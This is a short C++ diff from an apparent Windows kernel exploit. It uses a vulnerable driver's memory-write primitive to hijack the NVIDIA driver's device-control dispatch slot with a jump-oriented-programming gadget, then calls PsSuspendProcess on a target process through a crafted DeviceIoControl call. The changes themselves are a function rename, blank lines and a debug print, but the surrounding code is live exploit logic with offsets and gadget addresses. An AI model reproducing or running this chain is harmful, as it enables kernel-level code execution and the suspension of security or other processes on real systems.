@@ -47,6 +47,8 @@ void startjop(VulnerableDriver& driver, const kerneloffsets& offsets, UINT64 tar
     driver.Write(fakeObject + 0x58, ntosBase + offsets.PsSuspendProcess); // Target API
 
     // pivot gadget
+    
+
     driver.Write(ioctlSlotAddr, nvBase + 0xFB6F); //jmp qword [rcx+0x20]
 
     printf("first jump at: %llx\n", ioctlSlotAddr);
@@ -54,11 +56,12 @@ void startjop(VulnerableDriver& driver, const kerneloffsets& offsets, UINT64 tar
 
     printf(" last write, running load\n");
     DWORD bytesRet; UINT64 buf = 0; OVERLAPPED ov = { 0 };
+
     DeviceIoControl(hDevice, 0x222000, &buf, 8, &buf, 8, &bytesRet, &ov);
 }
 
 
-void RegisterBlockingCallback(VulnerableDriver& driver, const kerneloffsets& offsets, UINT64 targetEProcess) {
+void setupjop(VulnerableDriver& driver, const kerneloffsets& offsets, UINT64 targetEProcess) {
     UINT64 nvBase = getkrnlbase(driver, offsets, "nvlddmkm.sys");
     UINT64 ntosBase = offsets.NTOSKRNLbase;
 
@@ -80,8 +83,12 @@ void RegisterBlockingCallback(VulnerableDriver& driver, const kerneloffsets& off
 
     printf("[+] about to send payload. nvidia base: %llx\n [+] driver object: %llx\n", nvBase, driverObject);
 
+   
+
     if (driverObject) {
         UINT64 ioctlSlotAddr = driverObject + 0x70 + (0x0E * 8); // IRP_MJ_DEVICE_CONTROL
+        printf("ioctlslotaddress we are overwriding: %llx\n", ioctlSlotAddr);
+
         startjop(driver, offsets, targetEProcess, nvBase, ntosBase, deviceObject, ioctlSlotAddr, hDevice);
     }
     return;
